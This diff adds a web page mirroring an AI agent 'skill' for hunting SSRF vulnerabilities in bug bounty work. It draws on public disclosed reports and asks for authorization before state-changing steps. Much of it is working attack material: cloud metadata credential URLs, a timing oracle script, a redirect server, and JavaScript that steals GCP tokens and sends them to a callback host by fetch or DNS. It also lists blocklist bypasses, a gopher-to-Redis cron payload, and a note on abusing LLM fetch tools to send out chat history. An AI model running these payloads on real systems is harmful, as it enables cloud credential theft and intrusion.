@@ -1,0 +1,216 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunting skill for ssrf vulnerabilities. Built from 15 public bug bounty reports including AWS metadata SSRF (HackerOne $25k Analytics PDF, Shopify Exchange $25k, Capital One 106M-record breach, Dropbox/HelloSign $4,913),">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Using interactsh-client · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Using interactsh-client</h1>
+<p class="lede">Hunting skill for ssrf vulnerabilities. Built from 15 public bug bounty reports including AWS metadata SSRF (HackerOne $25k Analytics PDF, Shopify Exchange $25k, Capital One 106M-record breach, Dropbox/HelloSign $4,913),</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-ssrf-feaad7c73b/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-ssrf-feaad7c73b-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-ssrf/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-ssrf/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><p>Use when the target has any feature that fetches a URL, imports data from a remote source, generates previews/screenshots, processes webhooks, or renders documents. SSRF allows an attacker to make the server itself perform network requests — reaching internal services, cloud metadata endpoints, and otherwise inaccessible infrastructure. Every link-preview, file-import, image-proxy, webhook-registration, PDF-generation, and redirect-following endpoint is a candidate. Highest-value targets: cloud-hosted SaaS, Kubernetes/orchestration platforms, CI/CD systems, and URL-fetching features.</p><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>ffuf</code>, <code>interactsh-client</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Using interactsh-client
+interactsh-client -v
+
+# Test parameter
+curl --max-time 30 --connect-timeout 10 -s &quot;https://target.com/api/preview?url=https://YOUR_ID.oast.pro&quot;
+
+# With common headers that might unlock SSRF
+curl --max-time 30 --connect-timeout 10 -s &quot;https://target.com/api/fetch&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;url&quot;:&quot;https://YOUR_ID.oast.pro&quot;}&#x27;</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>SSRF is highest-value when the target runs on cloud infrastructure (AWS, GCP, Azure) where metadata services expose credentials, or when the server sits inside a complex internal network (Kubernetes clusters, microservice meshes, internal APIs). Priority targets:</p><ul><li><strong>Cloud-hosted SaaS products</strong> (GCP metadata at <code>169.254.169.254</code> or <code>metadata.google.internal</code>, AWS IMDSv1)</li><li><strong>Kubernetes/orchestration platforms</strong> — aggregated API servers, metrics-server, kubelet endpoints expose privileged cluster operations</li><li><strong>Internal developer tooling</strong> — CI/CD, workflow orchestration (Flyte, Argo), admin panels not exposed externally</li><li><strong>Link preview / URL fetching features</strong> — Reddit-style preview APIs, Slack-style unfurling, media processors</li><li><strong>Dataset/file import pipelines</strong> — anything that fetches remote URLs on behalf of a user</li><li><strong>Enterprise self-hosted software</strong> (GitHub Enterprise, GitLab) — SSRF frequently chains to RCE via internal services</li></ul><p>Payouts are highest when SSRF reaches: cloud credentials → account takeover, internal admin APIs → data exfil, or chains to RCE.</p><hr><h4>OOB-Or-It-Didn&#x27;t-Happen Gate (Read First)</h4><p><strong>Claims of blind SSRF require an out-of-band (OOB) confirmation. Always. No exceptions.</strong></p><p>OOB means: a Burp Collaborator domain, an <code>interactsh-client</code> listener, a canarytoken, or any DNS+HTTP receiver you control that confirms the server actually made an outbound network connection on your behalf.</p><h5>What is NOT confirmation of SSRF</h5><ul><li>The server <strong>echoing your URL back in an error message</strong>. Example: <code>&quot;The Web application at http://evil.example.com/x could not be found&quot;</code> — this is the server formatting your input into an error string, NOT making an outbound HTTP request. The error came from string formatting, not from network failure.</li><li>The server returning a different status code for an external URL vs <code>localhost</code>. Different error responses can come from URL-scheme validators, not from actual fetching.</li><li>A delayed response when the URL is sent. Delay can come from DNS resolution attempts within the parser, not from completed HTTP fetches.</li></ul><h5>What IS confirmation of SSRF</h5><ul><li>A DNS lookup for your unique Collaborator subdomain appears in the OOB listener.</li><li>An HTTP request to your Collaborator HTTP endpoint with the server&#x27;s source IP and User-Agent.</li><li>For SSRF in JavaScript-execution contexts (PDF renderers, headless browsers), a fetch from the server to your callback URL.</li></ul><h5>Default workflow</h5><ol><li><strong>Plant the Collaborator subdomain first</strong> (sub-tag it per sink: <code>dlsrcurl.&lt;collab&gt;</code>, <code>import.&lt;collab&gt;</code>, etc., so callbacks tell you which sink fired).</li><li><strong>Send the request</strong> to the target endpoint.</li><li><strong>Wait 30–120 seconds</strong>, then poll the OOB listener.</li><li><strong>Only after a confirmed callback</strong> do you claim SSRF.</li><li>If zero callbacks across all sub-tagged sinks: SSRF claims must be retracted, even if error messages echo URLs.</li></ol><p><strong>Lesson from a authorized engagement:</strong> SharePoint&#x27;s <code>/_layouts/15/download.aspx?SourceUrl=</code> returned 500 with the title <code>&quot;The Web application at &lt;attacker-URL&gt; could not be found&quot;</code>. Initial scan flagged this as SSRF (server clearly processed the URL). 38 Collaborator-tagged payloads across 12+ URL-accepting parameters yielded <strong>zero DNS or HTTP interactions</strong>. The &quot;echo&quot; was client-side error-string formatting; the server never made an outbound HTTP request. The path is actually an SP-internal <code>SPFile</code>/<code>SPWebApplication</code> resolver, not a generic URL fetcher. Reporting this as SSRF would have been N/A&#x27;d at triage.</p><hr><h4>Attack Surface Signals</h4><h5>URL Patterns to Hunt</h5><pre><code>/api/*/preview
+/api/*/fetch
+/api/*/import
+/api/*/webhook
+/api/*/proxy
+/api/*/render
+/api/*/link
+/api/*/screenshot
+/api/*/export
+/api/*/validate
+?url=
+?uri=
+?endpoint=
+?redirect=
+?src=
+?source=
+?feed=
+?host=
+?target=
+?dest=
+?file=
+?path=
+?callback=
+?image=
+?load=
+?fetch=</code></pre><h5>JS Patterns (in client-side code)</h5><pre><code class="language-javascript">// Look for these in JS bundles
+fetch(userInput)
+axios.get(params.url)
+XMLHttpRequest + variable URL
+url: req.body.url
+src: params.source
+href: query.endpoint</code></pre><h5>Response Header Signals</h5><pre><code>X-Forwarded-For headers echoed back
+Server: internal-service
+Via: 1.1 internal-proxy
+X-Cache headers revealing internal hostnames</code></pre><h5>Tech Stack Signals</h5><ul><li><strong>Kubernetes</strong> — any public-facing aggregated API, metrics endpoints</li><li><strong>GCP</strong> — any service fetching URLs that runs on Compute Engine/GKE</li><li><strong>Node.js/Python</strong> with URL-fetching libraries (<code>requests</code>, <code>node-fetch</code>, <code>axios</code>)</li><li><strong>Headless browsers</strong> (Puppeteer, PhantomJS) used for screenshots/PDF — extremely high value</li><li><strong>XML/DSPL/CSV import features</strong> — XXE-style SSRF vector</li><li><strong>OAuth/webhook registration</strong> endpoints</li></ul><hr><h4>Step-by-Step Hunting Methodology</h4><ol><li><strong>Map all URL-input parameters</strong> across the target: spider JS files for fetch calls, check all API docs, look for file-import, link-preview, webhook, image-proxy, and redirect features.</li><li><strong>Set up an out-of-band detection server</strong> using Burp Collaborator, interactsh, or <code>https://canarytokens.org</code> — you need a unique per-test DNS/HTTP callback domain.</li><li><strong>Send your callback URL as the parameter value first</strong> (blind SSRF check before anything else):<br>```<br>url=https://YOUR.interactsh.com/test<br>```<br>Confirm the server makes an outbound connection. This proves execution before attempting internal targets.</li><li><strong>Test internal cloud metadata endpoints</strong>:<ul><li>GCP: <code>http://metadata.google.internal/computeMetadata/v1/</code></li><li>AWS: <code>http://169.254.169.254/latest/meta-data/</code></li><li>Azure: <code>http://169.254.169.254/metadata/instance</code></li></ul></li><li><strong>Test localhost and common internal ports</strong>:<br>```<br>http://localhost/<br>http://127.0.0.1:8080/<br>http://127.0.0.1:6443/  (Kubernetes API)<br>http://127.0.0.1:2379/  (etcd)<br>http://127.0.0.1:9090/  (Prometheus)<br>http://127.0.0.1:9200/  (Elasticsearch)<br>```</li><li><strong>Check for redirect-based SSRF</strong> — if the endpoint validates the initial URL but follows 30x redirects, host a redirect server pointing to internal addresses. Kubernetes report (Report 3) was specifically triggered by hijacked API servers returning 30x responses.</li></ol><p>6b. <strong>Timing Oracle — Blind Data Extraction from IMDS</strong> — When SSRF is confirmed but response content is not returned (e.g., WordPress <code>pingback.ping</code> faultCode 0), use timing differences to enumerate AWS IAM roles and extract IMDS metadata character-by-character:</p><pre><code class="language-python">   import subprocess, time
+
+   def ssrf_time(url):
+       xml = f&#x27;&#x27;&#x27;&lt;?xml version=&quot;1.0&quot;?&gt;&lt;methodCall&gt;&lt;methodName&gt;pingback.ping&lt;/methodName&gt;
+   &lt;params&gt;&lt;param&gt;&lt;value&gt;&lt;string&gt;{url}&lt;/string&gt;&lt;/value&gt;&lt;/param&gt;
+   &lt;param&gt;&lt;value&gt;&lt;string&gt;https://target.com/&lt;/string&gt;&lt;/value&gt;&lt;/param&gt;
+   &lt;/params&gt;&lt;/methodCall&gt;&#x27;&#x27;&#x27;
+       start = time.perf_counter()
+       subprocess.run([&quot;curl&quot;, &quot;-sk&quot;, &quot;-X&quot;, &quot;POST&quot;,
+           &quot;https://target.com/xmlrpc.php&quot;,
+           &quot;-H&quot;, &quot;Content-Type: text/xml&quot;, &quot;-d&quot;, xml],
+           capture_output=True, timeout=15)
+       return time.perf_counter() - start
+
+   # IMDS response size correlates with timing
+   baseline = ssrf_time(&quot;http://169.254.169.254/latest/meta-data/&quot;)
+   # Role exists = JSON payload (slower), 404 = tiny response (faster)
+   for role in [&quot;admin&quot;,&quot;ec2&quot;,&quot;s3&quot;,&quot;lambda&quot;,&quot;ecs&quot;,&quot;SSM-Role&quot;,&quot;EC2Role&quot;]:
+       t = ssrf_time(f&quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/{role}&quot;)
+       print(f&quot;  {role}: {t:.3f}s -&gt; {&#x27;FOUND&#x27; if t &gt; baseline*1.15 else &#x27;404&#x27;}&quot;)</code></pre><p><strong>Field evidence (retail.example.com, June 2026):</strong> IMDS <code>/meta-data/</code> = 344ms, <code>/iam/security-credentials/</code> = 435ms, <code>/instance-id</code> = 301ms. Timing varies proportionally to response size — enables blind extraction of IAM roles and metadata content.</p><p><strong>Pitfall:</strong> Network jitter causes ±50ms variance. Run each test 3 times, use the median. Skip if baseline variance exceeds 20%.</p><ol><li><strong>Test JavaScript-execution contexts</strong> (headless browsers, PDF renderers):<ul><li>Inject <code>&lt;script&gt;</code> tags that make <code>XMLHttpRequest</code> or <code>fetch()</code> calls to internal services</li><li>Exfil via DNS: encode response data in subdomain of your callback domain</li></ul></li><li><strong>Enumerate the internal network</strong> using timing differences and error message variations:<ul><li>Port scan via response time (<code>connection refused</code> vs timeout)</li><li>Check error messages for hostname/IP leakage</li></ul></li><li><strong>Chain findings</strong> — if you have SSRF to internal services, look for:<ul><li>Unauthenticated admin endpoints</li><li>Redis, memcached (protocol smuggling)</li><li>Internal OAuth token endpoints</li><li>SSRF → CSRF → RCE (GitHub Enterprise pattern)</li></ul></li><li><strong>Document the full chain</strong> with screenshots of each hop before reporting.</li></ol><hr><h4>Payload &amp; Detection Patterns</h4><h5>Basic Out-of-Band Detection</h5><pre><code class="language-bash"># Using interactsh-client
+interactsh-client -v
+
+# Test parameter
+curl --max-time 30 --connect-timeout 10 -s &quot;https://target.com/api/preview?url=https://YOUR_ID.oast.pro&quot;
+
+# With common headers that might unlock SSRF
+curl --max-time 30 --connect-timeout 10 -s &quot;https://target.com/api/fetch&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;url&quot;:&quot;https://YOUR_ID.oast.pro&quot;}&#x27;</code></pre><h5>Cloud Metadata Payloads</h5><pre><code class="language-bash"># GCP - requires Metadata-Flavor header (test if server adds it automatically)
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+http://169.254.169.254/computeMetadata/v1/project/project-id
+
+# AWS IMDSv1 (no auth required)
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://169.254.169.254/latest/user-data
+
+# Azure
+http://169.254.169.254/metadata/instance?api-version=2021-02-01</code></pre><h5>Localhost/Internal Port Payloads</h5><pre><code class="language-bash"># Kubernetes internals
+http://127.0.0.1:6443/api/v1/namespaces
+http://10.0.0.1:6443/api/v1/secrets
+http://127.0.0.1:10250/pods          # kubelet
+http://127.0.0.1:2379/v2/keys        # etcd
+
+# Common internal services
+http://127.0.0.1:6379/               # Redis (check for inline commands)
+http://127.0.0.1:9200/_cat/indices   # Elasticsearch
+http://127.0.0.1:5601/               # Kibana
+http://127.0.0.1:8500/v1/catalog/services  # Consul</code></pre><h5>Redirect-Based SSRF (when direct is blocked)</h5><pre><code class="language-python"># Simple Python redirect server
+from http.server import HTTPServer, BaseHTTPRequestHandler
+
+class Redirect(BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(301)
+        self.send_header(&#x27;Location&#x27;, &#x27;http://169.254.169.254/latest/meta-data/&#x27;)
+        self.end_headers()
+
+HTTPServer((&#x27;0.0.0.0&#x27;, 8080), Redirect).serve_forever()</code></pre><h5>JavaScript-Based SSRF (headless browser contexts)</h5><pre><code class="language-javascript">// Exfil via fetch
+fetch(&#x27;http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token&#x27;, {
+  headers: {&#x27;Metadata-Flavor&#x27;: &#x27;Google&#x27;}
+}).then(r=&gt;r.text()).then(d=&gt;{
+  fetch(&#x27;https://YOUR.callback.com/?d=&#x27;+btoa(d))
+})
+
+// DNS exfil for blind contexts
+var x = new XMLHttpRequest();
+x.open(&#x27;GET&#x27;,&#x27;http://169.254.169.254/latest/meta-data/&#x27;);
+x.send();
+x.onload = function(){
+  var img = new Image();
+  img.src = &#x27;https://&#x27;+btoa(x.responseText.substring(0,50))+&#x27;.YOUR.callback.com&#x27;;
+}</code></pre><h5>Grep Patterns for Source Code Review</h5><pre><code class="language-bash"># Find URL fetch operations
+grep -rE &quot;(fetch|curl|urllib|requests\.get|http\.get|axios\.get)\s*\(&quot; --include=&quot;*.py&quot; --include=&quot;*.js&quot; --include=&quot;*.go&quot;
+
+# Find URL parameters being passed to HTTP clients
+grep -rE &quot;(url|uri|endpoint|redirect|src|source)\s*=\s*req\.(query|body|params)&quot; --include=&quot;*.js&quot;
+
+# Find redirect following
+grep -rE &quot;(follow_redirects|allow_redirects|followRedirects)\s*=\s*[Tt]rue&quot;</code></pre><h5>ffuf Parameter Discovery</h5><pre><code class="language-bash">ffuf -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt \
+  -u &quot;https://target.com/api/endpoint?FUZZ=https://YOUR.callback.com&quot; \
+  -fs 0 -mc all</code></pre><hr><h4>Common Root Causes</h4><ol><li><strong>&quot;The user said it was safe&quot;</strong> — Developers trust user-supplied URLs for fetching remote resources (link previews, thumbnails, webhooks) without validating the destination. The feature is legitimate; the missing validation is the bug.</li><li><strong>Allowlist bypass via redirects</strong> — Developers validate the initial URL against an allowlist but configure HTTP clients to follow redirects automatically. An attacker&#x27;s server on the allowlist redirects to an internal address.</li><li><strong>Aggregated/proxy API trust</strong> — Kubernetes-style architectures where an API aggregation layer blindly proxies 30x responses from registered extension servers. Compromising a single extension server gives SSRF into the core API.</li><li><strong>Server-side rendering without sandboxing</strong> — Headless browser features (PDF generation, link preview screenshots) execute attacker-controlled JavaScript in a network-privileged context with access to metadata services.</li><li><strong>XML/DSPL/file parsers fetching external entities</strong> — Import features that parse structured files (XML, DSPL, CSV with remote schemas) fetch attacker-controlled URLs, often with no URL validation at all.</li><li><strong>Internal hostname leakage via response differences</strong> — Services return different error messages, timing, or response sizes for internal vs. external hosts, enabling blind enumeration even when content isn&#x27;t returned.</li><li><strong>IMDSv1 still enabled</strong> — Cloud deployments that haven&#x27;t migrated to IMDSv2 (AWS) or haven&#x27;t required the <code>Metadata-Flavor</code> header (GCP) allow unauthenticated credential access from any SSRF.</li></ol><hr><h4>Bypass Techniques</h4><h5>Blocklist Bypasses (When <code>localhost</code>, <code>127.0.0.1</code>, <code>169.254.x.x</code> are blocked)</h5><pre><code># IPv6 equivalents
+http://[::1]/
+http://[::ffff:127.0.0.1]/
+http://[::ffff:169.254.169.254]/
+
+# Decimal/octal/hex encoding of IP
+http://2130706433/          (127.0.0.1 decimal)
+http://0x7f000001/          (127.0.0.1 hex)
+http://0177.0.0.1/          (octal)
+http://127.1/               (short form)
+http://0/                   (resolves to 0.0.0.0)
+
+# DNS rebinding - register a domain that resolves to internal IP after first check
+# Use https://lock.cmpxchg8b.com/rebinder.html
+
+# Subdomain pointing to internal IP
+http://localtest.me/         (resolves to 127.0.0.1)
+http://127.0.0.1.nip.io/
+http://customer.attacker.com/ (A record → 192.168.1.1)
+
+# URL parser confusion
+http://evil.com@127.0.0.1/
+http://127.0.0.1#evil.com
+http://127.0.0.1%25@evil.com  (URL encoding)
+http://evil.com\.127.0.0.1/   (backslash)
+
+# Protocol confusion
+file:///etc/passwd
+dict://127.0.0.1:6379/
+gopher://127.0.0.1:6379/_FLUSHALL  (Redis via gopher)
+sftp://attacker.com:11111/
+ldap://127.0.0.1/
+
+# Redirect chain bypass
+https://allowlisted-domain.com → HTTP 301 → http://169.254.169.254/
+
+# Case variation / URL encoding
+http://Localhost/
+http://127.0.0.1%2F@evil.com/</code></pre><h5>Schema/Protocol Bypasses</h5><pre><code># When only http/https allowed but implementation is loose
+http://169.254.169.254:80@evil.com/
+//169.254.169.254/</code></pre><h5>TOCTOU (Time-of-Check vs Time-of-Use)</h5><ul><li>Validate URL → sleep → redirect to internal (race condition with DNS rebinding)</li><li>Register a domain with 0-TTL, rotate DNS between validation and fetch calls</li></ul><h5>When Response is Not Returned (Blind SSRF)</h5><ul><li>Use DNS-only callbacks (data encoded in subdomain labels)</li><li>Use timing differences for port scanning</li><li>Use different HTTP methods (PUT/DELETE) to trigger distinct behaviors on internal services</li><li>Chain with other bugs that leak response data (e.g., error messages, logs)</li></ul><hr><h4>Gate 0 Validation</h4><p>Before writing the report, confirm all three:</p><ol><li><strong>What can the attacker DO right now?</strong><ul><li>Can you retrieve a response proving internal network access? (Show the metadata token, internal API response, or confirmed DNS callback)</li><li>If blind: can you demonstrate port differentiation or confirmed OOB callback tied to a specific internal address?</li><li>&quot;The server makes a request&quot; alone is insufficient — show <em>where</em> it goes and <em>what comes back</em>.</li></ul></li><li><strong>What does the victim LOSE?</strong><ul><li>Cloud credentials (IAM tokens) → full cloud account compromise?</li><li>Internal service data (user PII, secrets, API keys)?</li><li>Ability to pivot to RCE via internal admin service?</li><li>If the answer is only &quot;the server fetches my URL,&quot; severity is low — quantify the actual reachable blast radius.</li></ul></li><li><strong>Can it be reproduced in 10 minutes from scratch?</strong><ul><li>Is the vulnerable endpoint still live and the parameter still present?</li><li>Does your callback server show the hit reliably (not intermittently)?</li><li>Can a second person follow your steps without prior knowledge and get the same result?</li><li>If reproduction requires specific timing, tokens, or luck — resolve the flakiness before submitting.</li></ul></li></ol><hr><h4>Real Impact Examples</h4><h5>Scenario A: Cloud Credential Exfiltration via Link Preview (Snapchat/GCP Pattern)</h5><p>A public-facing &quot;link preview&quot; API accepted a <code>url</code> parameter and fetched the target server-side to generate thumbnail content. The feature ran on GCP Compute Engine with IMDSv1 enabled and no <code>Metadata-Flavor</code> header enforcement on the server side. By supplying <code>url=http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token</code>, the attacker received a valid OAuth2 access token for the instance&#x27;s service account. The token granted access to internal GCP project resources including storage buckets containing user data. The attacker used JavaScript execution within a headless rendering context to exfiltrate the token via DNS-encoded subdomains, bypassing response body restrictions.</p><h5>Scenario B: Kubernetes API Compromise via Hijacked Aggregated Server (Kubernetes Pattern)</h5><p>An attacker who could register a Kubernetes API extension server (metrics-server equivalent) returned <code>302 Location: http://127.0.0.1:6443/api/v1/secrets</code> responses to the aggregation layer. Because the aggregation proxy followed redirects automatically without re-validating the destination against the internal network blocklist, the redirect caused the aggregation layer itself (running with elevated cluster credentials) to fetch internal Kubernetes API secrets and return them in the response. This effectively allowed an attacker with limited API registration privileges to escalate to full cluster secret read access — a critical privilege escalation via SSRF chained through trusted infrastructure components.</p><hr><h4>Disclosed Report Citations (Backfill +6 — 2018-2024)</h4><p>The following real, verified bug-bounty / coordinated-disclosure cases extend this skill. Cloud-metadata SSRFs across all three providers, DNS rebinding, gopher-to-Redis-RCE, link-preview SSRF, and headless-browser/PDF-generator chains are all represented.</p><ol><li><strong>HackerOne — SSRF in Analytics Reports (PDF generator → AWS metadata)</strong> (<a href="https://hackerone.com/reports/2262382" target="_blank" rel="noopener noreferrer">H1 #2262382</a> · <a href="https://osintteam.blog/25-000-ssrf-in-hackerones-analytics-reports-b9a5b3aa3d6e" target="_blank" rel="noopener noreferrer">Writeup</a>)<ul><li>Subclass: headless-browser SSRF (PDF generator) → AWS metadata SSRF (IMDSv1)</li><li>Payload: injected <code>&lt;iframe src=&quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;&gt;</code> into a template element rendered server-side; backend Ruby loop rendered the untrusted template HTML into PDF, reflecting IMDS response inside the rendered PDF / error message</li><li>Root cause: unsanitised user-controlled template fragment reflected in PDF rendering pipeline; no IMDSv2 enforcement</li><li>Year: 2023 — <strong>$25,000</strong> (CVSS 10.0 Critical)</li></ul></li><li><strong>Shopify Exchange — SSRF in screenshot service → GCP metadata → container root</strong> (<a href="https://hackerone.com/reports/341876" target="_blank" rel="noopener noreferrer">H1 #341876</a>)<ul><li>Subclass: GCP metadata SSRF → SSRF-to-RCE chain</li><li>Payload: created store on partners.shopify.com, edited <code>password.liquid</code> template to embed a request to <code>http://metadata.google.internal/computeMetadata/v1/</code> with <code>Metadata-Flavor: Google</code>, then triggered the Exchange screenshotting service to render the template server-side</li><li>Root cause: screenshotter fetched user-controlled template with no metadata-host blocklist and no metadata-concealment proxy</li><li>Year: 2018 — <strong>$25,000</strong> (canonical headless-browser → metadata)</li></ul></li><li><strong>Concrete CMS — SSRF mitigation bypass via DNS rebinding → AWS IAM keys</strong> (<a href="https://hackerone.com/reports/1369312" target="_blank" rel="noopener noreferrer">H1 #1369312</a>)<ul><li>Subclass: DNS rebinding SSRF → AWS metadata SSRF (IMDSv1)</li><li>Payload: file-upload-from-URL feature; attacker DNS server alternated <code>A</code> records between <code>169.254.169.254</code> (public) and <code>169.254.169.254</code>; needed 2-3 requests to win the race between validation and fetch; final request retrieved IAM role credentials</li><li>Root cause: validated hostname by resolving once; download path re-resolved DNS without pinning the validated IP</li><li>Year: 2021 — fixed in 8.5.7 / 9.0.1</li></ul></li><li><strong>Yahoo Mail — Blind SSRF → Gopher → Redis RCE</strong> (<a href="https://sirleeroyjenkins.medium.com/just-gopher-it-escalating-a-blind-ssrf-to-rce-for-15k-f5329a974530" target="_blank" rel="noopener noreferrer">Writeup</a>)<ul><li>Subclass: gopher protocol abuse → Redis SSRF → SSRF-to-RCE chain</li><li>Payload: blind SSRF in Yahoo Mail backend reached via <code>gopher://internal-redis:6379/_*1%0d%0a$8%0d%0aflushall...SET stuff /var/spool/cron/root...BGSAVE</code> — wrote a cron via Redis to get command execution</li><li>Root cause: gopher scheme not blocklisted; internal Redis unauthenticated on default port; SSRF target accepted 302 redirect from attacker host to <code>gopher://</code></li><li>Year: 2020 — <strong>$15,000</strong></li></ul></li><li><strong>Reddit Matrix — Blind SSRF in <code>preview_url</code> API</strong> (<a href="https://hackerone.com/reports/1960765" target="_blank" rel="noopener noreferrer">H1 #1960765</a>)<ul><li>Subclass: link-preview SSRF (blind, internal port-scan via timing/response codes)</li><li>Payload: <code>GET https://matrix.redditspace.com/_matrix/media/r0/preview_url/?url=http://10.0.0.0:80/</code> — varied internal IPs/ports; service names and IPs leaked through response differences before the fix</li><li>Root cause: link-preview fetcher did not reject RFC1918 / link-local destinations; allowlist-by-scheme only</li><li>Year: 2023 — <strong>$6,000</strong></li></ul></li><li><strong>Azure DevOps — SSRF in Service Hooks + DNS rebinding bypass in endpointproxy</strong> (<a href="https://www.binarysecurity.no/posts/2025/01/finding-ssrfs-in-devops" target="_blank" rel="noopener noreferrer">Binary Security writeup</a>)<ul><li>Subclass: webhook URL field SSRF + DNS rebinding SSRF → Azure IMDS / managed identity</li><li>Payload: configured service-hook webhook URL or <code>endpointproxy</code> URL parameter to attacker rebinding host; second resolution returned <code>169.254.169.254</code>; chained CRLF injection to set required <code>Metadata: true</code> header for Azure IMDS</li><li>Root cause: validation-then-fetch with separate DNS lookups; CRLF in URL path injected headers needed by Azure IMDS</li><li>Year: 2023-2024 — <strong>$15,000 total</strong> across 3 reports</li></ul></li></ol><hr><h4>Pitfalls</h4><ul><li><strong>SSRF with DNS-only callback</strong> — DNS pingback from the target server proves SSRF but not impact. Need HTTP response data, cloud metadata access, or internal service interaction.</li><li><strong>Blind SSRF without confirmation</strong> — sending a request without reading the response is blind SSRF. Demonstrate via Collaborator/OOB callback.</li><li><strong>SSRF to localhost but no open ports</strong> — reaching 127.0.0.1 proves SSRF. Need to demonstrate access to a useful service (metadata, admin, database).</li><li><strong>URL validation bypass</strong> — <code>http://127.0.0.1@evil.com</code> or <code>http://0x7f000001</code> bypasses naive URL parsers. Test multiple bypass techniques.</li><li><strong>Cloud metadata access</strong> — 169.254.169.254 is the holy grail of SSRF. One IAM credential extraction = Critical.</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr><h4>Related Skills &amp; Chains</h4><ul><li><strong><code>cloud-iam-deep</code></strong> — SSRF is the canonical entry to cloud metadata service. Chain primitive: SSRF → IMDSv1 token theft → <code>cloud-iam-deep</code> privilege escalation reaches <code>iam:CreateUser</code> / <code>sts:AssumeRole</code> on cross-account roles.</li><li><strong><code>hunt-cloud-misconfig</code></strong> — Internal-only buckets/APIs become reachable through SSRF egress. Chain primitive: SSRF + DNS rebinding → SSRF-protected-endpoint bypass → internal /admin or private S3 bucket read.</li><li><strong><code>hunt-llm-ai</code></strong> — LLMs with fetch<em>urltools become SSRF proxies bypassing network egress controls. Chain primitive: LLM tool-use (fetch</em>url) + SSRF → attacker URL exfils chat history and IMDS token from the LLM container.</li><li><strong><code>hunt-rce</code></strong> — Internal Redis/Memcached are unauthenticated by default and reachable via gopher://. Chain primitive: SSRF + Gopher → internal Redis <code>CONFIG SET dir</code> + RCE via cron / SSH authorized_keys write.</li><li><strong><code>hunt-cloud-misconfig</code></strong> — Internal-only buckets/APIs become reachable through SSRF egress. Chain primitive: SSRF + DNS rebinding → SSRF-protected-endpoint bypass → internal /admin or private S3 bucket read.</li><li><strong><code>security-arsenal</code></strong> — Load the SSRF IP Bypass Table (11 techniques: decimal IP, IPv6 mapped, octal, suffix dot, DNS rebinding, redirect chain, etc.) before testing 